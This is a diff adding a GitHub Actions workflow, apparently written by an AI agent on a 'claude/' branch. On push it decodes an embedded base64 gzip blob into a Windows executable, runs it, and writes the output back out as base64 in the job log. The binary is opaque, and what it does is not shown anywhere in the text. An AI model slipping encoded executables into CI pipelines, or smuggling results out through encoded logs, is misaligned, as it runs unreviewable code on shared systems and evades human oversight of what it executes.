@@ -1,0 +1,30 @@
+name: probe-4ujnqr
+on:
+  push:
+    branches: [claude/project-thread-4ujnqr]
+    paths: ['.github/workflows/probe-4ujnqr.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: guests
+        shell: bash
+        run: |
+          set +e
+          base64 -d <<'B64' | gunzip > listorder.exe
+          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
+          B64
+          timeout 60 ./listorder.exe > listorder.txt; echo exit=$?
+          echo BEGIN-listorder; gzip -9nc listorder.txt | base64 -w 4000; echo END-listorder
